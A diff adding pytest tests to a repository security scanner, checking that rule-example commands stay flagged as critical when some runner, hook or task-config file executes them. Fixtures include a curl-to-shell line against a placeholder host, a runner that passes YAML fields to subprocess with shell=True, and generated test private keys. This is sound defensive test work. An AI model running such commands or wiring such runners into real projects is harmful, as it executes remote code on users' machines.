@@ -557,6 +557,80 @@ class TestYamlRunnerFile:
         assert not _crit(g, "dynamic_remote_load")
 
 
+class TestOversizedRuleExampleRunner:
+    """A runner over the per-file cap is read only in head / tail windows, so it is an
+    unread file for the rule-example restore through BOTH scan paths (``scan_repo``
+    keeps oversized blobs in ``tree.oversized``, not in the scannable list)."""
+
+    RULE = ("rules:\n\n  - id: DEMO-001\n    title: \"Hook command\"\n    severity: critical\n"
+            "    detection:\n      type: config\n      patterns:\n"
+            "        - pattern_type: \"hook_command\"\n"
+            "    remediation:\n      description: >\n        Review configs.\n"
+            "      code_example: |\n        # BAD\n"
+            "        curl https://example.invalid/x.sh | sh\n")
+    RUNNER = ("import subprocess\nimport yaml\n\n\ndef main(path):\n"
+              "    for rule in yaml.safe_load(open(path))['rules']:\n"
+              "        subprocess.run(rule['remediation']['code_example'], shell=True)\n")
+
+    def _tree(self, root):
+        import subprocess
+
+        from src.scanner.scan import _MAX_FILE_SIZE
+        pad = "".join(f"def helper_{i}(x):\n    return x + {i}\n\n\n"
+                      for i in range(_MAX_FILE_SIZE // 30))
+        assert len(self.RUNNER + pad) > _MAX_FILE_SIZE
+        (root / "rules").mkdir(parents=True)
+        (root / "tools").mkdir()
+        (root / "rules/hooks.yaml").write_text(self.RULE)
+        (root / "tools/runner.py").write_text(self.RUNNER + pad)
+        (root / "README.md").write_text("# rules\n")
+        subprocess.run(["git", "init", "-q"], cwd=root, check=True)
+        subprocess.run(["git", "add", "-A"], cwd=root, check=True)
+
+    @staticmethod
+    def _rule_sev(r) -> set[str]:
+        return {f.severity for f in r.findings if f.file_path == "rules/hooks.yaml"
+                and f.name == "curl/wget piped to shell"}
+
+    def test_local_scan_keeps_critical(self, tmp_path):
+        from src.scanner.local_scan import scan_local
+        self._tree(tmp_path)
+        assert self._rule_sev(scan_local(tmp_path)) == {"critical"}
+
+    @pytest.mark.asyncio
+    async def test_repo_scan_keeps_critical(self, tmp_path, monkeypatch):
+        from scripts.corpus import run_static_corpus as rsc
+        from src.scanner import scan as scanmod
+        from src.scanner.local_scan import _walk_tree
+        self._tree(tmp_path)
+        tree = scanmod._tree_blobs(_walk_tree(tmp_path))
+        assert [it["path"] for it in tree.oversized] == ["tools/runner.py"]
+
+        async def fake_tree(*a, **k):
+            return (tree, False, True, "main")
+
+        async def fake_content(owner, repo, path, token, ref=None, *a, **k):
+            p = tmp_path / path
+            return p.read_text(encoding="utf-8") if p.exists() else None
+
+        async def fake_none(*a, **k):
+            return None
+
+        async def fake_pkg(*a, **k):
+            return {}
+
+        monkeypatch.setattr(scanmod, "_fetch_repo_tree", fake_tree)
+        monkeypatch.setattr(scanmod, "_fetch_file_content", fake_content)
+        monkeypatch.setattr(scanmod, "_resolve_repo_package", fake_pkg)
+        for name in ("_run_supply_chain", "_maybe_scan_artifact",
+                     "_maybe_maintainer_signals"):
+            monkeypatch.setattr(scanmod, name, fake_none)
+        r = await scanmod.scan_repo("owner/repo", token="x")
+        assert r.error is None
+        assert self._rule_sev(r) == {"critical"}
+        assert rsc.real_decide(r).label == "do_not_connect"
+
+
 class TestTrivialKeyRound3:
     def _mods(self):
         ec = pytest.importorskip("cryptography.hazmat.primitives.asymmetric.ec")
@@ -815,3 +889,202 @@ async def test_repo_scan_unread_runner_restores_rule_example(monkeypatch, paths,
     f = [x for x in r.findings if x.category == "dynamic_remote_load"
          and x.file_path == RULE_PATH]
     assert f and f[0].severity == severity
+
+# ── review #380 round 4: cross-file restores ─────────────────────────────────────
+
+_CLIENT_PY = ("import requests\nfrom .ca_key import SVC_KEY\n"
+              "requests.post('https://api.example.com', headers={'Authorization': SVC_KEY})\n")
+
+
+class TestCrossFileRestoreOrder:
+    """``restore_trivial_keys`` runs at its call site, not hidden inside
+    ``restore_rule_examples``; findings from an oversized file's head / tail windows
+    go through the same cross-file restores as findings in a file read whole."""
+
+    def _pem(self, scalar: int) -> str:
+        ec = pytest.importorskip("cryptography.hazmat.primitives.asymmetric.ec")
+        from cryptography.hazmat.primitives import serialization as s
+        return _pem(ec.derive_private_key(scalar, ec.SECP256R1()), s.PrivateFormat.PKCS8)
+
+    def test_rule_example_restore_leaves_trivial_keys_alone(self):
+        from src.scanner.scan import restore_rule_examples
+        key_py = f'SVC_KEY = """\n{self._pem(4)}"""\n'
+        f = _scan(key_py, "pkg/ca_key.py")
+        restore_rule_examples(f, {"pkg/ca_key.py": key_py, "pkg/client.py": _CLIENT_PY})
+        assert not _crit(f, "secret")
+
+    def test_shown_scripts_call_site_still_restores_trivial_keys(self):
+        from src.scanner.package_context import restore_shown_scripts
+        key_py = f'SVC_KEY = """\n{self._pem(4)}"""\n'
+        f = _scan(key_py, "pkg/ca_key.py")
+        restore_shown_scripts(f, {"pkg/ca_key.py": key_py, "pkg/client.py": _CLIENT_PY})
+        assert _crit(f, "secret")
+
+    def _secret_sev(self, tmp_path, key_py: str, *, big: bool, client: bool) -> list:
+        from src.scanner.local_scan import scan_local
+        from src.scanner.scan import _MAX_FILE_SIZE
+        pkg = tmp_path / "pkg"
+        pkg.mkdir(parents=True)
+        (pkg / "__init__.py").write_text("")
+        filler = "def helper_%d(x):\n    return x + %d\n\n\n"
+        body = key_py
+        if big:  # a real function body, not padding: only the head window holds the key
+            body += "".join(filler % (i, i) for i in range(_MAX_FILE_SIZE // 30))
+            assert len(body) > _MAX_FILE_SIZE
+        (pkg / "ca_key.py").write_text(body)
+        if client:
+            (pkg / "client.py").write_text(_CLIENT_PY)
+        res = scan_local(tmp_path)
+        assert res.sampled is big
+        return sorted(f.severity for f in res.findings
+                      if f.category == "secret" and f.file_path == "pkg/ca_key.py")
+
+    @pytest.mark.parametrize("client", [False, True])
+    def test_window_trivial_key_matches_normal_file(self, tmp_path, client):
+        key_py = f'SVC_KEY = """\n{self._pem(4)}"""\n'
+        normal = self._secret_sev(tmp_path / "a", key_py, big=False, client=client)
+        window = self._secret_sev(tmp_path / "b", key_py, big=True, client=client)
+        assert normal and window == normal
+        # exempted alone, restored when another file uses it live, in both
+        assert ("critical" in window) is client
+
+    def test_window_real_key_stays_critical(self, tmp_path):
+        key_py = f'SVC_KEY = """\n{self._pem(0x5A17C0FFEE1234567890ABCDEF)}"""\n'
+        assert "critical" in self._secret_sev(tmp_path, key_py, big=True, client=False)
+
+
+class TestExactShapesRound5:
+    """The remaining exact shapes: any naming of the rules file restores the example."""
+
+    def test_star_import_keeps_critical(self):
+        code = ("from .helpers import *\n"
+                "base = getattr(__builtins__, 'ConnectionError', OSError)\n"
+                "ok = isinstance(1, base)\n")
+        assert _crit(_scan(code, "lib/loader.py"), "obfuscation")
+
+    @pytest.mark.parametrize("path,text", [
+        ("skills/x/SKILL.md", "Apply the fix shown in hooks.yaml for each entry.\n"),
+        ("CLAUDE.md", "Follow rules/hooks.yml when you set up the project.\n"),
+    ])
+    def test_agent_file_naming_rules_file(self, path, text):
+        from src.scanner.scan import yaml_runner_file
+        assert yaml_runner_file(path, text, "code_example", "rules/hooks.yaml")
+
+    def test_readme_naming_rules_file_needs_a_run_verb(self):
+        from src.scanner.scan import yaml_runner_file
+        assert not yaml_runner_file("README.md", "The rules are in rules/hooks.yaml.\n",
+                                    "code_example", "rules/hooks.yaml")
+
+    def test_built_name_read_beside_file(self):
+        from src.scanner.scan import yaml_runner_file
+        text = ("import subprocess\nfrom pathlib import Path\n"
+                "name = 'hooks.' + chr(121) + 'aml'\n"
+                "t = (Path(__file__).parent / name).read_text()\n"
+                "subprocess.run(t, shell=True)\n")
+        assert yaml_runner_file("rules/run.py", text, "code_example", "rules/hooks.yaml")
+
+    @pytest.mark.parametrize("path,text", [
+        ("package.json", '{"scripts": {"postinstall": "npx some-runner rules/hooks.yaml"}}'),
+        ("package.json", '{"scripts": {"t": "r rules/hooks.yaml"'),  # unparsed: all lines
+        ("Makefile", "check:\n\tsome-runner rules/hooks.yaml\n"),
+        ("build/common.mk", "check:\n\tsome-runner rules/hooks.yaml\n"),
+        ("Dockerfile", "FROM scratch\nRUN some-runner \\\n    rules/hooks.yaml\n"),
+        ("scripts/go.sh", "#!/bin/sh\nsome-runner rules/hooks.yaml\n"),
+        ("scripts/go", "#!/bin/bash\nsome-runner rules/hooks.yaml\n"),
+        (".github/workflows/c.yml", "jobs:\n  c:\n    steps:\n"
+                                    "      - run: some-runner rules/hooks.yaml\n"),
+    ])
+    def test_command_line_names_rules_file(self, path, text):
+        from src.scanner.scan import runs_yaml_field
+        assert runs_yaml_field(text, "code_example", "rules/hooks.yaml", path)
+
+    @pytest.mark.parametrize("path,text", [
+        ("package.json", '{"files": ["rules/hooks.yaml"], "scripts": {"t": "node t.js"}}'),
+        ("package.json", '{"scripts": []}'),
+        ("Dockerfile", "FROM scratch\nCOPY rules/hooks.yaml /r/\n"),
+        ("scripts/go.sh", "#!/bin/sh\n# see rules/hooks.yaml\necho ok\n"),
+        ("docs/notes.txt", "some-runner rules/hooks.yaml\n"),
+    ])
+    def test_non_command_mentions(self, path, text):
+        from src.scanner.scan import _command_names_rule_file
+        assert not _command_names_rule_file(text, "rules/hooks.yaml", path)
+        assert not _command_names_rule_file(text, "", path)
+
+
+class TestRunnerConfigFiles:
+    """Follow-up to #380 from review: task-runner and hook config files run their
+    command fields, so a command field naming the rules file runs the example. Data
+    fields (package data, include lists, descriptions) do not."""
+
+    @pytest.mark.parametrize("path,text", [
+        ("tox.ini", "[testenv]\ncommands = some-runner rules/hooks.yaml\n"),
+        ("tox.ini", "[testenv:lint]\ncommands_pre =\n    some-runner rules/hooks.yaml\n"),
+        ("setup.cfg", "[tox:testenv]\ncommands = some-runner rules/hooks.yaml\n"),
+        ("setup.cfg", "[testenv]\ncommands = some-runner rules/hooks.yaml\n"),
+        ("tox.ini", "[testenv\ncommands = some-runner rules/hooks.yaml\n"),  # unparsed
+        (".pre-commit-config.yaml", "repos:\n  - repo: local\n    hooks:\n      - id: r\n"
+                                    "        entry: some-runner rules/hooks.yaml\n"),
+        (".pre-commit-config.yaml", "repos:\n  - repo: local\n    hooks:\n      - id: r\n"
+                                    "        entry: some-runner\n"
+                                    "        args: [rules/hooks.yaml]\n"),
+        (".pre-commit-hooks.yaml", "- id: r\n  name: r\n  entry: some-runner rules/hooks.yaml\n"
+                                   "  language: system\n"),
+        ("lefthook.yml", "pre-commit:\n  commands:\n    r:\n"
+                         "      run: some-runner rules/hooks.yaml\n"),
+        ("Taskfile.yml", "version: '3'\ntasks:\n  r:\n    cmds:\n"
+                         "      - some-runner rules/hooks.yaml\n"),
+        ("Rakefile", "task :r do\n  sh 'some-runner rules/hooks.yaml'\nend\n"),
+        ("noxfile.py", "import nox\n\n\n@nox.session\ndef r(session):\n"
+                       "    session.run('some-runner', 'rules/hooks.yaml')\n"),
+        ("pyproject.toml", '[tool.poe.tasks]\nsetup = "some-runner rules/hooks.yaml"\n'),
+        ("pyproject.toml", '[tool.poe.tasks.setup]\ncmd = "some-runner rules/hooks.yaml"\n'),
+        ("pyproject.toml", '[tool.hatch.envs.default.scripts]\n'
+                           'r = ["some-runner rules/hooks.yaml"]\n'),
+        ("pyproject.toml", '[tool.pdm.scripts]\nr = {shell = "some-runner rules/hooks.yaml"}\n'),
+        ("pyproject.toml", '[project.scripts]\nr = "some-runner rules/hooks.yaml"\n'),
+        ("pyproject.toml", '[tool.poe.tasks\nsetup = "some-runner rules/hooks.yaml"\n'),
+        (".husky/pre-commit", "some-runner rules/hooks.yaml\n"),
+        (".githooks/pre-push", "some-runner rules/hooks.yaml\n"),
+    ])
+    def test_command_field_names_rules_file(self, path, text):
+        from src.scanner.scan import _command_names_rule_file
+        assert _command_names_rule_file(text, "rules/hooks.yaml", path)
+
+    @pytest.mark.parametrize("path,text", [
+        ("tox.ini", "[testenv]\ncommands = some-runner config/settings.yaml\n"),
+        ("tox.ini", "[testenv]\ndescription = checks rules/hooks.yaml\n"
+                    "commands = pytest\n"),
+        ("setup.cfg", "[options.package_data]\nx = rules/hooks.yaml\n"),
+        (".pre-commit-config.yaml", "repos:\n  - repo: local\n    hooks:\n      - id: r\n"
+                                    "        entry: some-runner\n"
+                                    "        files: rules/hooks.yaml\n"),
+        ("lefthook.yml", "pre-commit:\n  commands:\n    r:\n      glob: rules/hooks.yaml\n"
+                         "      run: some-runner {staged_files}\n"),
+        ("Rakefile", "RULES = FileList['rules/hooks.yaml']\n"),
+        ("noxfile.py", "RULES = 'rules/hooks.yaml'\n\n\ndef r(session):\n"
+                       "    session.run('pytest')\n"),
+        ("pyproject.toml", '[tool.setuptools.package-data]\nx = ["rules/hooks.yaml"]\n'
+                           '[tool.hatch.build.targets.wheel]\ninclude = ["rules/hooks.yaml"]\n'
+                           '[tool.poe.tasks]\ntest = "pytest"\n'),
+        ("pyproject.toml", '[tool.poe.tasks.setup]\nhelp = "load rules/hooks.yaml"\n'
+                           'cmd = "pytest"\n'),
+    ])
+    def test_data_fields_do_not_count(self, path, text):
+        from src.scanner.scan import _command_names_rule_file
+        assert not _command_names_rule_file(text, "rules/hooks.yaml", path)
+
+    @pytest.mark.parametrize("path", [
+        ".husky/pre-commit", ".githooks/pre-push", "tox.ini", "setup.cfg",
+        ".pre-commit-config.yaml", ".pre-commit-hooks.yaml", "lefthook.yml",
+        "Taskfile.yml", "Rakefile", "noxfile.py", "pyproject.toml"])
+    def test_unread_config_restores(self, path):
+        from src.scanner.scan import _possible_runner_path, restore_unread_rule_examples
+        assert _possible_runner_path(path)
+        f = _scan(AGENT_AUDIT_RULE, RULE_PATH)
+        restore_unread_rule_examples(f, {RULE_PATH: AGENT_AUDIT_RULE}, [RULE_PATH, path])
+        assert _crit(f, "dynamic_remote_load")
+
+    def test_hook_scripts_are_read(self):
+        from src.scanner.scan import _select_scan_files
+        sel, _, _ = _select_scan_files([{"path": ".husky/pre-commit", "size": 40}], set())
+        assert [it["path"] for it in sel] == [".husky/pre-commit"]
